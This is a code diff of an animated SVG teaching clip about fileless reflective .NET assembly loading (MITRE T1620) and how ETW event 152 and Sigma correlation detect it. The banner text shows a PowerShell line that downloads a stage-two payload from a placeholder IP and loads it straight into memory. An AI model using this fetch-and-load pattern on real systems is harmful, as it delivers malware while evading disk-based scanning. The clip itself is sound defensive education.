@@ -41,9 +41,9 @@ const BEATS = [
 
 const CAMERAS = [
   { id: 'WIDE', transform: 'scale(1)' },
-  { id: '0.00 KG SCALE', transform: 'scale(1.26) translate(115px, -20px)' },
-  { id: 'AIR-TUBE DRONE', transform: 'scale(1.28) translate(-5px, -16px)' },
-  { id: 'CLR ETW 152', transform: 'scale(1.26) translate(-115px, -18px)' },
+  { id: '0.00 KG SCALE', transform: 'scale(1.24) translate(110px, -12px)' },
+  { id: 'AIR-TUBE RAM', transform: 'scale(1.25) translate(-4px, -10px)' },
+  { id: 'CLR ETW 152', transform: 'scale(1.25) translate(-110px, -12px)' },
 ];
 
 export function AmsiStep4ReflectiveLoadClip() {
@@ -51,29 +51,33 @@ export function AmsiStep4ReflectiveLoadClip() {
     const q = (sel: string) => root.querySelectorAll(sel);
     const tl = gsap.timeline();
 
-    tl.set(q('.amsi4-capsule'), { y: -90, opacity: 0.95 });
-    tl.set(q('.amsi4-drone'), { scale: 0.45, opacity: 0, y: -24, transformOrigin: '0px 0px' });
-    tl.set(q('.amsi4-beam'), { opacity: 0, scaleX: 0.15, transformOrigin: '165px 38px' });
+    tl.set(q('.amsi4-capsule'), { y: -76, opacity: 0.95 });
+    tl.set(q('.amsi4-drone'), { scale: 0.45, opacity: 0, transformOrigin: '0px 0px' });
+    tl.set(q('.amsi4-ram-cards'), { opacity: 0.25, y: 10 });
+    tl.set(q('.amsi4-beam'), { strokeDasharray: 220, strokeDashoffset: 220, opacity: 0 });
     tl.set(q('.amsi4-etw-card'), { opacity: 0.35, y: 8 });
-    tl.set(q('.amsi4-bar'), { opacity: 0.25, y: 12 });
+    tl.set(q('.amsi4-sigma'), { opacity: 0.28, y: 10 });
 
+    // Beat 01: HTTPS capsule drops down pneumatic air-tube
     tl.addLabel('b0').call(() => setBeat(0), [], 'b0');
-    tl.to(q('.amsi4-capsule'), { y: 36, opacity: 1, duration: clipPace.travel, ease: 'power2.inOut' }, 'b0');
-    tl.to({}, { duration: clipPace.hold });
+    tl.to(q('.amsi4-capsule'), { y: 42, opacity: 1, duration: clipPace.travel, ease: 'power2.inOut' }, 'b0');
 
-    tl.addLabel('b1').call(() => setBeat(1), [], 'b1');
-    tl.to(q('.amsi4-capsule'), { opacity: 0, duration: 0.3, ease: 'power2.out' }, 'b1');
-    tl.to(q('.amsi4-drone'), { scale: 1, opacity: 1, y: 0, duration: clipPace.teach, ease: 'back.out(1.6)' }, 'b1+=0.15');
-    tl.to({}, { duration: clipPace.hold });
+    // Beat 02: Reflective Assembly::Load maps PE + CLR Heap mid-air
+    tl.addLabel('b1', `+=${clipPace.hold}`).call(() => setBeat(1), [], 'b1');
+    tl.to(q('.amsi4-capsule'), { opacity: 0, duration: 0.4 }, 'b1');
+    tl.to(q('.amsi4-drone'), { scale: 1, opacity: 1, duration: clipPace.travel, ease: 'back.out(1.6)' }, 'b1+=0.15');
+    tl.to(q('.amsi4-ram-cards'), { opacity: 1, y: 0, duration: 0.85, ease: 'power2.out' }, 'b1+=0.35');
 
-    tl.addLabel('b2').call(() => setBeat(2), [], 'b2');
-    tl.to(q('.amsi4-drone'), { y: -10, duration: 0.65, yoyo: true, repeat: 1, ease: 'sine.inOut' }, 'b2');
-    tl.to({}, { duration: clipPace.hold });
+    // Beat 03: Zero-disk scale confirmation
+    tl.addLabel('b2', `+=${clipPace.hold}`).call(() => setBeat(2), [], 'b2');
+    tl.to(q('.amsi4-drone'), { y: -6, duration: 0.6, yoyo: true, repeat: 1, ease: 'sine.inOut' }, 'b2');
 
-    tl.addLabel('b3').call(() => setBeat(3), [], 'b3');
-    tl.to(q('.amsi4-beam'), { opacity: 0.85, scaleX: 1, duration: 0.55, ease: 'power2.out' }, 'b3');
-    tl.to(q('.amsi4-etw-card'), { opacity: 1, y: 0, duration: 0.5, ease: 'power2.out' }, 'b3+=0.2');
-    tl.to(q('.amsi4-bar'), { opacity: 1, y: 0, duration: clipPace.teach, ease: 'power2.out' }, 'b3+=0.25');
+    // Beat 04: Emerald CLR ETW 152 optical beam catches untethered drone + Sigma hit
+    tl.addLabel('b3', `+=${clipPace.hold}`).call(() => setBeat(3), [], 'b3');
+    tl.to(q('.amsi4-beam'), { strokeDashoffset: 0, opacity: 1, duration: clipPace.travel, ease: 'power2.out' }, 'b3');
+    tl.to(q('.amsi4-etw-card'), { opacity: 1, y: 0, duration: 0.8, ease: 'power2.out' }, 'b3+=0.25');
+    tl.to(q('.amsi4-sigma'), { opacity: 1, y: 0, duration: 0.8, ease: 'power2.out' }, 'b3+=0.5');
+
     tl.to({}, { duration: clipPace.end });
     return tl;
   }, []);
@@ -81,219 +85,263 @@ export function AmsiStep4ReflectiveLoadClip() {
   return (
     <AnimeClipStage
       testId="technical-clip-amsi-step4"
-      stageLabel="STEP #4"
+      stageLabel="STEP 04 · ZERO-DISK HTTPS STREAM & REFLECTIVE RAM LOAD"
       mitreId="T1620"
       beats={BEATS}
       cameras={CAMERAS}
       build={build}
     >
-      <svg
-        viewBox="0 0 1200 640"
-        className="block h-full w-full"
-        role="img"
-        aria-label="Workshop cross-section showing padlocked warehouse door and 0.00 kg digital floor scale on the left, overhead pneumatic glass air-tube streaming 184 KB HTTPS payload into a hovering reflective drone at 0x000001E4A2100000 in the center, and emerald DotNETRuntime ETW Event ID 152 optical sensor catching the empty-path load on the right"
-      >
+      <svg viewBox="0 0 1200 640" className="w-full h-full select-none" aria-label="Step 4 zero-disk HTTPS download, reflective RAM execution, and CLR ETW 152 diagram">
         <defs>
-          <linearGradient id="amsi4-wall" x1="0" y1="0" x2="0" y2="1">
-            <stop offset="0%" stopColor="#162033" />
-            <stop offset="100%" stopColor="#0a101d" />
-          </linearGradient>
-          <linearGradient id="amsi4-steel" x1="0" y1="0" x2="0" y2="1">
-            <stop offset="0%" stopColor="#475569" />
-            <stop offset="100%" stopColor="#1e293b" />
-          </linearGradient>
           <linearGradient id="amsi4-brass" x1="0" y1="0" x2="1" y2="1">
             <stop offset="0%" stopColor="#fef08a" />
-            <stop offset="50%" stopColor="#f59e0b" />
-            <stop offset="100%" stopColor="#92400e" />
+            <stop offset="55%" stopColor="#ca8a04" />
+            <stop offset="100%" stopColor="#854d0e" />
           </linearGradient>
-          <linearGradient id="amsi4-beam" x1="1" y1="0" x2="0" y2="0">
-            <stop offset="0%" stopColor="#10b981" stopOpacity="0.82" />
-            <stop offset="100%" stopColor="#10b981" stopOpacity="0.08" />
-          </linearGradient>
-          <pattern id="amsi4-hazard" width="24" height="14" patternUnits="userSpaceOnUse" patternTransform="rotate(-35)">
-            <rect width="12" height="14" fill="#f59e0b" />
-            <rect x="12" width="12" height="14" fill="#0f172a" />
-          </pattern>
-          <clipPath id="amsi4-tube-clip">
-            <rect x="-44" y="0" width="88" height="196" />
-          </clipPath>
         </defs>
 
         <FilmBackdrop prefix="amsi4" />
 
-        {/* Workshop Backdrop */}
-        <rect x="24" y="48" width="1152" height="436" rx="14" fill="url(#amsi4-wall)" stroke="#334155" strokeWidth="2" />
-        <line x1="28" y1="74" x2="1172" y2="74" stroke="#334155" strokeWidth="5" />
-        <rect x="26" y="424" width="1148" height="58" fill="#0f172a" />
-        <rect x="26" y="418" width="1148" height="10" fill="url(#amsi4-hazard)" opacity="0.85" />
-
-        {/* Header */}
-        <text x="28" y="30" fill="#94a3b8" fontSize="12" fontFamily={FONT} letterSpacing="0.12em">
-          ZERO-DISK HTTPS PULL &amp; REFLECTIVE RAM LOAD · 198.51.100.74:443 (184 KB) → 0x000001E4A2100000
-        </text>
-        <text x="1172" y="30" textAnchor="end" fill="#c084fc" fontSize="12" fontFamily={FONT}>
-          0 BYTES ON NTFS · CLR ETW EID 152
-        </text>
-
-        {/* LEFT BAY: Padlocked Warehouse Receiving Door + 0.00 KG Digital Floor Scale */}
-        <g transform="translate(56, 126)">
-          {/* Steel warehouse door jamb & lintel */}
-          <rect x="18" y="0" width="234" height="22" rx="4" fill="url(#amsi4-hazard)" />
-          <rect x="26" y="22" width="218" height="196" rx="4" fill="url(#amsi4-steel)" stroke="#64748b" strokeWidth="2.4" />
-          <line x1="135" y1="22" x2="135" y2="218" stroke="#0f172a" strokeWidth="4" />
-          {/* Door panels */}
-          <rect x="42" y="40" width="76" height="62" rx="3" fill="#1e293b" stroke="#475569" />
-          <rect x="152" y="40" width="76" height="62" rx="3" fill="#1e293b" stroke="#475569" />
-          {/* Chain bar + Heavy Brass Padlock */}
-          <rect x="86" y="132" width="98" height="10" rx="4" fill="#cbd5e1" />
-          <path d="M 122 132 L 122 118 A 13 13 0 0 1 148 118 L 148 132" fill="none" stroke="#e2e8f0" strokeWidth="5" />
-          <rect x="116" y="132" width="38" height="36" rx="5" fill="url(#amsi4-brass)" stroke="#fef08a" strokeWidth="1.6" />
-          <circle cx="135" cy="150" r="4" fill="#0f172a" />
-          <text x="135" y="198" textAnchor="middle" fill="#cbd5e1" fontSize="9.8" fontWeight="700" fontFamily={FONT}>
-            WAREHOUSE DOOR LOCKED
+        {/* TOP TELEMETRY BANNER */}
+        <g transform="translate(28, 20)">
+          <rect width="1144" height="44" rx="8" fill="#130f26" stroke="#7e22ce" strokeWidth="1.5" />
+          <rect x="0" y="0" width="8" height="44" rx="4" fill="#a855f7" />
+          <text x="22" y="27" fill="#f8fafc" fontFamily={FONT} fontSize="13.5" fontWeight="700">
+            WebClient.DownloadData(&quot;https://198.51.100.74/assets/stage2.bin&quot;)  -&gt;  [Assembly]::Load($bytes)
           </text>
-
-          {/* Digital Floor Scale Platform */}
-          <rect x="0" y="228" width="270" height="64" rx="8" fill="#052e16" stroke="#10b981" strokeWidth="2.4" />
-          <text x="135" y="254" textAnchor="middle" fill="#86efac" fontSize="14.5" fontWeight="800" fontFamily={FONT}>
-            FLOOR SCALE: 0.00 KG
-          </text>
-          <text x="135" y="278" textAnchor="middle" fill="#fde68a" fontSize="9.8" fontWeight="700" fontFamily={FONT}>
-            0 Bytes NTFS · No Sysmon EID 11
+          <text x="1124" y="27" textAnchor="end" fill="#d8b4fe" fontFamily={FONT} fontSize="12.5" fontWeight="700">
+            MITRE T1620 · ZERO-DISK REFLECTIVE LOAD
           </text>
         </g>
 
-        {/* CENTER BAY: Overhead Pneumatic Glass Air-Tube + Mid-Air Levitation Ring + Hovering Drone */}
-        <g transform="translate(384, 52)">
-          {/* Source label above pneumatic tube */}
-          <rect x="52" y="6" width="296" height="44" rx="8" fill="#3b0764" stroke="#a855f7" strokeWidth="2" />
-          <text x="200" y="25" textAnchor="middle" fill="#f3e8ff" fontSize="10.8" fontWeight="800" fontFamily={FONT}>
-            HTTPS AIR-TUBE · 198.51.100.74:443
-          </text>
-          <text x="200" y="42" textAnchor="middle" fill="#fde68a" fontSize="9.4" fontFamily={FONT}>
-            WebClient.DownloadData (184 KB · Sysmon 3)
+        {/* LEFT BAY: PADLOCKED NTFS WAREHOUSE DOOR & 0.00 KG FLOOR SCALE */}
+        <g transform="translate(28, 82)">
+          <rect width="314" height="432" rx="10" fill="#0d1729" stroke="#10b981" strokeWidth="1.6" />
+          <rect width="314" height="32" rx="10" fill="#0a2820" />
+          <text x="14" y="21" fill="#34d399" fontFamily={FONT} fontSize="12" fontWeight="700">
+            1 · SEALED NTFS DOOR · 0.00 KG SCALE
           </text>
 
-          {/* Glass pneumatic tube & falling byte capsule */}
-          <g transform="translate(200, 50)" clipPath="url(#amsi4-tube-clip)">
-            <rect x="-34" y="0" width="68" height="148" fill="#38bdf8" fillOpacity="0.14" stroke="#7dd3fc" strokeWidth="2.4" />
-            <rect x="-40" y="4" width="80" height="10" rx="4" fill="#475569" />
-            <rect x="-40" y="138" width="80" height="10" rx="4" fill="#a855f7" />
-            <g className="amsi4-capsule">
-              <rect x="-22" y="42" width="44" height="62" rx="18" fill="#7e22ce" stroke="#e9d5ff" strokeWidth="2" />
-              <text x="0" y="70" textAnchor="middle" fill="#fef08a" fontSize="9.2" fontWeight="800" fontFamily={FONT}>
-                4D 5A
-              </text>
-              <text x="0" y="85" textAnchor="middle" fill="#f3e8ff" fontSize="8.5" fontFamily={FONT}>
-                184KB
-              </text>
+          {/* Steel Receiving Door + Brass Padlock */}
+          <g transform="translate(47, 50)">
+            <rect width="220" height="190" rx="6" fill="#1e293b" stroke="#64748b" strokeWidth="2" />
+            <line x1="110" y1="0" x2="110" y2="190" stroke="#0f172a" strokeWidth="4" />
+            <rect x="64" y="88" width="92" height="12" rx="4" fill="#94a3b8" />
+            {/* Padlock */}
+            <path d="M98 86 A12 12 0 0 1 122 86" fill="none" stroke="#cbd5e1" strokeWidth="5" />
+            <rect x="92" y="86" width="36" height="34" rx="5" fill="url(#amsi4-brass)" stroke="#fef08a" strokeWidth="1.4" />
+            <circle cx="110" cy="103" r="4" fill="#0f172a" />
+            <text x="110" y="162" textAnchor="middle" fill="#cbd5e1" fontFamily={FONT} fontSize="11" fontWeight="700">
+              NTFS DISK LOCKED
+            </text>
+          </g>
+
+          {/* Digital 0.00 KG Floor Scale */}
+          <g transform="translate(20, 258)">
+            <rect width="274" height="92" rx="8" fill="#062119" stroke="#10b981" strokeWidth="1.8" />
+            <text x="137" y="22" textAnchor="middle" fill="#6ee7b7" fontFamily={FONT} fontSize="10.5" fontWeight="700">
+              DIGITAL WAREHOUSE FLOOR SCALE
+            </text>
+            <text x="137" y="58" textAnchor="middle" fill="#34d399" fontFamily={FONT} fontSize="28" fontWeight="700">
+              0.00 KG
+            </text>
+            <text x="137" y="80" textAnchor="middle" fill="#a7f3d0" fontFamily={FONT} fontSize="10.5">
+              0 BYTES WRITTEN · 0 SYSMON EID 11
+            </text>
+          </g>
+
+          {/* Disk Scanner Verdict */}
+          <g transform="translate(20, 364)">
+            <rect width="274" height="52" rx="6" fill="#091220" stroke="#334155" strokeWidth="1.2" />
+            <text x="14" y="21" fill="#94a3b8" fontFamily={FONT} fontSize="10.5" fontWeight="700">
+              FILE-BASED AV / DISK SCANNERS:
+            </text>
+            <text x="14" y="40" fill="#e2e8f0" fontFamily={FONT} fontSize="11">
+              Silent — payload never hits NTFS
+            </text>
+          </g>
+        </g>
+
+        {/* CENTER BAY: PNEUMATIC AIR-TUBE + MID-AIR LEVITATION + VOLATILE RAM CARDS */}
+        <g transform="translate(360, 82)">
+          <rect width="452" height="432" rx="10" fill="#101226" stroke="#a855f7" strokeWidth="1.6" />
+          <rect width="452" height="32" rx="10" fill="#271440" />
+          <text x="14" y="21" fill="#e9d5ff" fontFamily={FONT} fontSize="12" fontWeight="700">
+            2 · TLS 1.3 AIR-TUBE -&gt; REFLECTIVE RAM LEVITATION
+          </text>
+
+          {/* Pneumatic Air-Tube */}
+          <g transform="translate(174, 40)">
+            <rect x="0" y="0" width="104" height="92" rx="4" fill="#38bdf8" fillOpacity="0.14" stroke="#7dd3fc" strokeWidth="1.8" />
+            <rect x="-6" y="0" width="116" height="10" rx="3" fill="#475569" />
+            <rect x="-6" y="82" width="116" height="10" rx="3" fill="#a855f7" />
+
+            {/* Descending 4D 5A Capsule */}
+            <g transform="translate(52, 46)">
+              <g className="amsi4-capsule">
+                <rect x="-24" y="-14" width="48" height="28" rx="12" fill="#9333ea" stroke="#fef08a" strokeWidth="2" />
+                <text x="0" y="4" textAnchor="middle" fill="#ffffff" fontFamily={FONT} fontSize="11" fontWeight="700">
+                  4D 5A
+                </text>
+              </g>
             </g>
           </g>
 
-          {/* Mid-Air Hovering Reconnaissance Drone */}
-          <g transform="translate(200, 246)">
-            <g className="amsi4-drone">
-              {/* 4 rotor shrouds & struts */}
-              <line x1="-76" y1="-26" x2="76" y2="26" stroke="#94a3b8" strokeWidth="6" strokeLinecap="round" />
-              <line x1="-76" y1="26" x2="76" y2="-26" stroke="#94a3b8" strokeWidth="6" strokeLinecap="round" />
-              {[
-                [-76, -26],
-                [76, -26],
-                [-76, 26],
-                [76, 26],
-              ].map(([rx, ry], idx) => (
-                <g key={idx} transform={`translate(${rx}, ${ry})`}>
-                  <ellipse cx="0" cy="0" rx="24" ry="10" fill="#2e1065" stroke="#c084fc" strokeWidth="2.4" />
-                  <circle cx="0" cy="0" r="5" fill="#fbbf24" />
-                </g>
-              ))}
-              {/* Brass gear ring & crimson core */}
-              <ellipse cx="0" cy="4" rx="48" ry="18" fill="none" stroke="url(#amsi4-brass)" strokeWidth="5" />
-              <polygon points="0,-28 28,0 0,28 -28,0" fill="#450a0a" stroke="#fb7185" strokeWidth="2.4" />
-              <circle cx="0" cy="0" r="9" fill="#fb7185" stroke="#fef08a" strokeWidth="1.6" />
-              <text x="0" y="-38" textAnchor="middle" fill="#fef08a" fontSize="10.2" fontWeight="800" fontFamily={FONT}>
-                REFLECTIVE PE/CLR DRONE
-              </text>
+          {/* Air-tube Metadata Tag */}
+          <text x="20" y="64" fill="#d8b4fe" fontFamily={FONT} fontSize="10.5" fontWeight="700">
+            SYSMON EID 3
+          </text>
+          <text x="20" y="80" fill="#cbd5e1" fontFamily={FONT} fontSize="10.5">
+            198.51.100.74:443
+          </text>
+          <text x="20" y="96" fill="#fde047" fontFamily={FONT} fontSize="10.5" fontWeight="700">
+            TLS 1.3 · 184 KB
+          </text>
+
+          {/* Hovering Drone + Magnetic Levitation Ring */}
+          <g transform="translate(226, 200)">
+            <ellipse cx="0" cy="48" rx="110" ry="18" fill="none" stroke="#a855f7" strokeWidth="3.5" />
+            <ellipse cx="0" cy="48" rx="76" ry="11" fill="none" stroke="#38bdf8" strokeWidth="1.8" strokeDasharray="6 4" />
+            <text x="0" y="76" textAnchor="middle" fill="#c084fc" fontFamily={FONT} fontSize="10.5" fontWeight="700">
+              ZERO FLOOR CONTACT · PID 5412 RAM ONLY
+            </text>
+
+            {/* Assembled Hover Drone */}
+            <g transform="translate(0, 2)">
+              <g className="amsi4-drone">
+                <line x1="-64" y1="-16" x2="64" y2="16" stroke="#94a3b8" strokeWidth="5" />
+                <line x1="-64" y1="16" x2="64" y2="-16" stroke="#94a3b8" strokeWidth="5" />
+                <circle cx="-64" cy="-16" r="14" fill="#1e1b4b" stroke="#a855f7" strokeWidth="3" />
+                <circle cx="64" cy="-16" r="14" fill="#1e1b4b" stroke="#a855f7" strokeWidth="3" />
+                <circle cx="-64" cy="16" r="14" fill="#1e1b4b" stroke="#a855f7" strokeWidth="3" />
+                <circle cx="64" cy="16" r="14" fill="#1e1b4b" stroke="#a855f7" strokeWidth="3" />
+                <circle cx="0" cy="0" r="30" fill="#1e293b" stroke="url(#amsi4-brass)" strokeWidth="4" />
+                <circle cx="0" cy="0" r="12" fill="#e11d48" />
+                <circle cx="0" cy="0" r="5" fill="#fecdd3" />
+              </g>
             </g>
           </g>
 
-          {/* Mid-air Magnetic Levitation Ring (clearly floating above floor!) */}
-          <ellipse cx="200" cy="316" rx="124" ry="20" fill="none" stroke="#a855f7" strokeWidth="5" />
-          <ellipse cx="200" cy="316" rx="92" ry="12" fill="none" stroke="#38bdf8" strokeWidth="2" strokeDasharray="8 6" />
-          <rect x="44" y="340" width="312" height="24" rx="6" fill="#1e0836" stroke="#a855f7" strokeWidth="1.4" />
-          <text x="200" y="356" textAnchor="middle" fill="#e9d5ff" fontSize="9.8" fontWeight="700" fontFamily={FONT}>
-            0x000001E4A2100000 · MEM_PRIVATE RWX (UNBACKED)
-          </text>
-        </g>
+          {/* Exact Volatile RAM Allocation Cards */}
+          <g transform="translate(18, 294)">
+            <g className="amsi4-ram-cards">
+              <rect width="416" height="58" rx="7" fill="#290f1d" stroke="#e11d48" strokeWidth="1.5" />
+              <text x="12" y="20" fill="#fda4af" fontFamily={FONT} fontSize="11" fontWeight="700">
+                UNBACKED PE :: 0x000001E4A2100000  (MEM_PRIVATE RWX · 184 KB)
+              </text>
+              <text x="12" y="42" fill="#fef08a" fontFamily={FONT} fontSize="10.5">
+                4D 5A 90 00 03 00 00 00 ...  |  FileObject = NULL
+              </text>
 
-        {/* Emerald CLR ETW Optical Catch Beam shining onto hovering drone */}
-        <g transform="translate(684, 258)">
-          <g className="amsi4-beam">
-            <polygon points="165,24 165,52 0,76 0,0" fill="url(#amsi4-beam)" />
+              <rect y="66" width="416" height="54" rx="7" fill="#1a122e" stroke="#a855f7" strokeWidth="1.4" />
+              <text x="12" y="86" fill="#e9d5ff" fontFamily={FONT} fontSize="11" fontWeight="700">
+                CLR HEAP :: 0x000001E4A2150000  (RW- · 96 KB)
+              </text>
+              <text x="12" y="106" fill="#d8b4fe" fontFamily={FONT} fontSize="10.5">
+                AssemblyName: Stage2Recon, Version=1.0.0.0
+              </text>
+            </g>
           </g>
         </g>
 
-        {/* RIGHT BAY: .NET Runtime ETW EID 152 Optical Sensor Pylon */}
-        <g transform="translate(848, 122)">
-          <rect x="0" y="0" width="300" height="296" rx="12" fill="url(#amsi4-steel)" stroke="#10b981" strokeWidth="2.4" />
-          <rect x="16" y="14" width="268" height="32" rx="6" fill="#052e16" stroke="#10b981" strokeWidth="1.2" />
-          <text x="150" y="34" textAnchor="middle" fill="#86efac" fontSize="11.2" fontWeight="700" fontFamily={FONT}>
-            OPTICAL SENSOR · CLR ETW 152
+        {/* EMERALD OPTICAL CATCH BEAM FROM RIGHT PYLON TO HOVERING DRONE */}
+        <path
+          className="amsi4-beam"
+          d="M846 284 L668 284"
+          stroke="#10b981"
+          strokeWidth="5"
+          strokeLinecap="round"
+          strokeDasharray="10 6"
+          fill="none"
+        />
+
+        {/* RIGHT BAY: .NET RUNTIME ETW EID 152 SENSOR PYLON & TELEMETRY */}
+        <g transform="translate(830, 82)">
+          <rect width="342" height="432" rx="10" fill="#0d1729" stroke="#10b981" strokeWidth="1.6" />
+          <rect width="342" height="32" rx="10" fill="#0a2820" />
+          <text x="14" y="21" fill="#34d399" fontFamily={FONT} fontSize="12" fontWeight="700">
+            3 · CLR ETW EID 152 OPTICAL CATCH
           </text>
 
-          {/* Optical lens emitter on left wall */}
-          <rect x="-12" y="156" width="16" height="44" rx="4" fill="#10b981" stroke="#a7f3d0" strokeWidth="1.6" />
+          {/* Optical Sensor Lens Graphic */}
+          <g transform="translate(18, 48)">
+            <rect width="306" height="92" rx="8" fill="#081e1a" stroke="#10b981" strokeWidth="1.4" />
+            <circle cx="44" cy="46" r="24" fill="#064e3b" stroke="#34d399" strokeWidth="3" />
+            <circle cx="44" cy="46" r="10" fill="#10b981" />
+            <text x="82" y="34" fill="#6ee7b7" fontFamily={FONT} fontSize="12" fontWeight="700">
+              .NET RUNTIME ETW SENSOR
+            </text>
+            <text x="82" y="54" fill="#e2e8f0" fontFamily={FONT} fontSize="11">
+              Microsoft-Windows-DotNETRuntime
+            </text>
+            <text x="82" y="74" fill="#fde047" fontFamily={FONT} fontSize="11" fontWeight="700">
+              EVENT ID 152 · AssemblyLoad
+            </text>
+          </g>
 
-          <g transform="translate(20, 62)">
+          {/* Raw ETW 152 Event Fields */}
+          <g transform="translate(18, 156)">
             <g className="amsi4-etw-card">
-              <rect x="0" y="0" width="260" height="122" rx="8" fill="#052e16" stroke="#34d399" strokeWidth="2" />
-              <text x="130" y="26" textAnchor="middle" fill="#86efac" fontSize="11.2" fontWeight="800" fontFamily={FONT}>
-                DOTNETRUNTIME EID 152
+              <rect width="306" height="258" rx="8" fill="#091220" stroke="#34d399" strokeWidth="1.5" />
+              <text x="14" y="24" fill="#34d399" fontFamily={FONT} fontSize="11" fontWeight="700">
+                CAPTURED RUNTIME TELEMETRY
               </text>
-              <text x="130" y="50" textAnchor="middle" fill="#fef08a" fontSize="9.8" fontWeight="700" fontFamily={FONT}>
-                FullyQualifiedPath: &quot;&quot; (EMPTY)
+              <line x1="14" y1="34" x2="292" y2="34" stroke="#1e3a32" strokeWidth="1" />
+
+              <text x="14" y="58" fill="#cbd5e1" fontFamily={FONT} fontSize="11">
+                ProcessId:      <tspan fill="#fde047" fontWeight="700">5412 (powershell.exe)</tspan>
               </text>
-              <text x="130" y="74" textAnchor="middle" fill="#f8fafc" fontSize="9.6" fontFamily={FONT}>
-                PE Base: 0x000001E4A2100000
+              <text x="14" y="82" fill="#cbd5e1" fontFamily={FONT} fontSize="11">
+                ClrInstanceID:  <tspan fill="#7dd3fc" fontWeight="700">12</tspan>
               </text>
-              <text x="130" y="96" textAnchor="middle" fill="#7dd3fc" fontSize="9.6" fontFamily={FONT}>
-                CLR Heap: 0x000001E4A2150000
+              <text x="14" y="106" fill="#cbd5e1" fontFamily={FONT} fontSize="11">
+                AssemblyName:
               </text>
-              <text x="130" y="114" textAnchor="middle" fill="#fda4af" fontSize="9.2" fontWeight="700" fontFamily={FONT}>
-                Unbacked MEM_PRIVATE RWX!
+              <text x="14" y="126" fill="#e9d5ff" fontFamily={FONT} fontSize="11" fontWeight="700">
+                Stage2Recon, Version=1.0.0.0
+              </text>
+
+              <rect x="12" y="142" width="282" height="44" rx="6" fill="#450a0a" stroke="#f43f5e" strokeWidth="1.4" />
+              <text x="22" y="160" fill="#fda4af" fontFamily={FONT} fontSize="10.5" fontWeight="700">
+                SMOKING GUN FIELD:
+              </text>
+              <text x="22" y="178" fill="#ffffff" fontFamily={FONT} fontSize="11.5" fontWeight="700">
+                FullyQualifiedPath = &quot;&quot; (EMPTY!)
+              </text>
+
+              <text x="14" y="210" fill="#6ee7b7" fontFamily={FONT} fontSize="10.5" fontWeight="700">
+                ALLOCATION VERDICT:
+              </text>
+              <text x="14" y="230" fill="#cbd5e1" fontFamily={FONT} fontSize="10.5">
+                MEM_PRIVATE · PAGE_EXECUTE_READWRITE
+              </text>
+              <text x="14" y="246" fill="#94a3b8" fontFamily={FONT} fontSize="10">
+                Zero warehouse receipt on NTFS disk
               </text>
             </g>
           </g>
-
-          <rect x="20" y="198" width="260" height="82" rx="8" fill="#090f1a" stroke="#38bdf8" strokeWidth="1.6" />
-          <text x="150" y="222" textAnchor="middle" fill="#7dd3fc" fontSize="10.2" fontWeight="700" fontFamily={FONT}>
-            CORRELATED NETWORK PROOF
-          </text>
-          <text x="150" y="244" textAnchor="middle" fill="#f8fafc" fontSize="9.6" fontFamily={FONT}>
-            Sysmon EID 3: powershell.exe (5412)
-          </text>
-          <text x="150" y="266" textAnchor="middle" fill="#fde68a" fontSize="9.6" fontFamily={FONT}>
-            → 198.51.100.74:443 (TLS 1.3 · 184 KB)
-          </text>
         </g>
 
-        {/* Bottom Forensic Telemetry Bar */}
-        <g transform="translate(88, 506)">
-          <g className="amsi4-bar">
-            <rect x="0" y="0" width="1024" height="90" rx="12" fill="#1e1b4b" stroke="#10b981" strokeWidth="2.4" />
-            <rect x="18" y="18" width="166" height="54" rx="8" fill="#052e16" stroke="#34d399" strokeWidth="1.6" />
-            <text x="101" y="41" textAnchor="middle" fill="#86efac" fontSize="11.5" fontWeight="800" fontFamily={FONT}>
-              SYSMON 3 + 152
+        {/* BOTTOM SIGMA DETECTION BAR */}
+        <g transform="translate(28, 530)">
+          <g className="amsi4-sigma">
+            <rect width="1144" height="88" rx="10" fill="#0b1726" stroke="#10b981" strokeWidth="1.5" />
+            <rect x="0" y="0" width="184" height="88" rx="10" fill="#064e3b" />
+            <text x="92" y="38" textAnchor="middle" fill="#6ee7b7" fontFamily={FONT} fontSize="12" fontWeight="700">
+              SIGMA CORRELATION
             </text>
-            <text x="101" y="60" textAnchor="middle" fill="#fde68a" fontSize="10" fontFamily={FONT}>
-              MITRE T1620
+            <text x="92" y="58" textAnchor="middle" fill="#ecfdf5" fontFamily={FONT} fontSize="11">
+              CLR 152 + SYSMON 3
             </text>
-            <text x="204" y="40" fill="#f8fafc" fontSize="13.2" fontWeight="700" fontFamily={FONT}>
-              FILELESS HUNT: Correlate Sysmon EID 3 + CLR ETW EID 152 (empty path) + unbacked RWX MZ headers
+
+            <text x="204" y="28" fill="#fde047" fontFamily={FONT} fontSize="12" fontWeight="700">
+              DotNETRuntime EventID: 152  AND  FullyQualifiedPath: &apos;&apos;  AND  AllocationType: &apos;MEM_PRIVATE&apos;
             </text>
-            <text x="204" y="66" fill="#fde68a" fontSize="11.2" fontFamily={FONT}>
-              Enforce PowerShell Constrained Language Mode (CLM) + WDAC to block both AMSI patching and Assembly.Load
+            <text x="204" y="50" fill="#7dd3fc" fontFamily={FONT} fontSize="12" fontWeight="700">
+              PageProtection: &apos;PAGE_EXECUTE_READWRITE&apos;  +  Sysmon EID 3 (198.51.100.74:443 · 184 KB)
+            </text>
+            <text x="204" y="72" fill="#cbd5e1" fontFamily={FONT} fontSize="11.5">
+              Proves fileless reflective execution in volatile RAM despite zero NTFS writes and blinded AMSI.
             </text>
           </g>
         </g>
